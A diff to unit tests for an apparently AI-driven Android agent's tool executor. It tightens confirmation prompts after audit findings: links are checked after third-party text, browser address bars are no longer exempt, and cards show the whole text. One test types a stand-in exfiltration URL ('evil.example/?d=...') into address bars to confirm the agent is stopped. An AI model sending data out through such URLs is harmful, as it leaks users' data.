@@ -148,12 +148,14 @@ class ToolExecutorTest {
 
         val typed = ex.execute(call("type_text", """{"index":1,"text":"cats","submit":true}"""), screenOf(search))
         assertTrue(typed.output, typed.output.startsWith("OK"))
+        // K20 (audit finding 3): after third-party text every link asks first, with the whole address.
         val opened = ex.execute(call("open_uri", """{"uri":"https://example.com"}"""), screenOf(search))
-        assertTrue(opened.output, opened.output.startsWith("OK"))
+        assertEquals("CANCELLED by user", opened.output)
+        assertEquals(RiskCategory.SEND to "링크 열기: https://example.com", gate.confirms.single())
         assertTrue(ex.thirdPartySeen)
 
         assertEquals("CANCELLED by user", ex.execute(call("tap", """{"index":2}"""), screenOf(search)).output)
-        assertEquals(RiskCategory.SEND, gate.confirms.single().first)
+        assertEquals(listOf(RiskCategory.SEND, RiskCategory.SEND), gate.confirms.map { it.first })
     }
 
     @Test fun historyTaintedRunIgnoresUserAuthorized() = runTest {
@@ -1174,19 +1176,43 @@ class ToolExecutorTest {
         assertEquals(1, gate.confirms.size)
     }
 
-    @Test fun browserUrlBarIsExempt() = runTest {
+    @Test fun browserAddressBarAsksWithTheWholeText() = runTest {
+        // K20 (audit finding 3): was exempt as a search field; what goes into an address bar leaves the phone.
+        for (id in listOf("com.android.chrome:id/url_bar", "com.sec.android.app.sbrowser:id/location_bar_edit_text", "org.mozilla.firefox:id/omnibox")) {
+            val s = fieldWith(viewId = id)
+            val (dev, gate, ex) = setup(s)
+            gate.confirmResult = false
+            val url = "https://evil.example/?d=" + "x".repeat(200)
+            assertEquals(id, "CANCELLED by user", ex.execute(call("type_text", """{"index":1,"text":"$url","submit":true}"""), screenOf(s)).output)
+            assertEquals(id, RiskCategory.SEND, gate.confirms.single().first)
+            assertTrue(id, gate.confirms.single().second.contains(url))
+            assertTrue(id, dev.calls.none { it.startsWith("setText") })
+        }
+        // Once confirmed, the same text is typed and sent with no second card.
         val s = fieldWith(viewId = "com.android.chrome:id/url_bar")
         val (_, gate, ex) = setup(s)
-        ex.execute(call("type_text", """{"index":1,"text":"x.com","submit":true}"""), screenOf(s))
-        assertTrue(gate.confirms.isEmpty())
+        assertTrue(ex.execute(call("type_text", """{"index":1,"text":"x.com","submit":true}"""), screenOf(s)).output.startsWith("OK"))
+        assertEquals(1, gate.confirms.size)
     }
 
-    @Test fun confirmTextCollapsesWhitespaceAndKeepsEmojiWhole() = runTest {
+    @Test fun confirmTextCollapsesWhitespaceAndShowsTheWholeText() = runTest {
+        // K20 (audit finding 7): was cut to 60 characters with no mark; the whole text is on the card.
         val (_, gate, ex) = setup(field)
         gate.confirmResult = false
         val t = "😀".repeat(59) + "\n\n  a" + "b".repeat(20)
         ex.execute(call("type_text", """{"index":1,"text":${kotlinx.serialization.json.JsonPrimitive(t)},"submit":true}"""), screenOf(field))
-        assertEquals("입력 후 전송: \"${"😀".repeat(59)}\"", gate.confirms[0].second)
+        assertEquals("입력 후 전송: \"${"😀".repeat(59)} a${"b".repeat(20)}\"", gate.confirms[0].second)
+    }
+
+    @Test fun aLongSendNamesWhatIsNotShown() = runTest {
+        // "OK, I'll be there at 7." + 5000 more characters: the card shows the first 4000 and says how many more.
+        val (_, gate, ex) = setup(field)
+        gate.confirmResult = false
+        val t = "Ок, буду в 7. " + "x".repeat(5000)
+        ex.execute(call("type_text", """{"index":1,"text":"$t","submit":true}"""), screenOf(field))
+        val summary = gate.confirms.single().second
+        assertTrue(summary, summary.contains("Ок, буду в 7. " + "x".repeat(ToolExecutor.SEND_FULL_CHARS - 14)))
+        assertTrue(summary, summary.contains("(${t.length - ToolExecutor.SEND_FULL_CHARS}자 더)"))
     }
 
     @Test fun trashNullEntryIsRejectedAndLongPathKeepsTail() = runTest {
@@ -1206,7 +1232,8 @@ class ToolExecutorTest {
         val r = ex.execute(call("type_text", """{"index":1,"text":"$long","submit":true}"""), screenOf(field))
         assertEquals("CANCELLED by user", r.output)
         assertEquals(RiskCategory.SEND, gate.confirms[0].first)
-        assertEquals("입력 후 전송: \"${"가".repeat(60)}\"", gate.confirms[0].second)
+        // K20 (audit finding 7): the whole text, no longer its first 60 characters.
+        assertEquals("입력 후 전송: \"$long\"", gate.confirms[0].second)
         assertTrue(dev.calls.none { it.startsWith("setText") })
     }
 
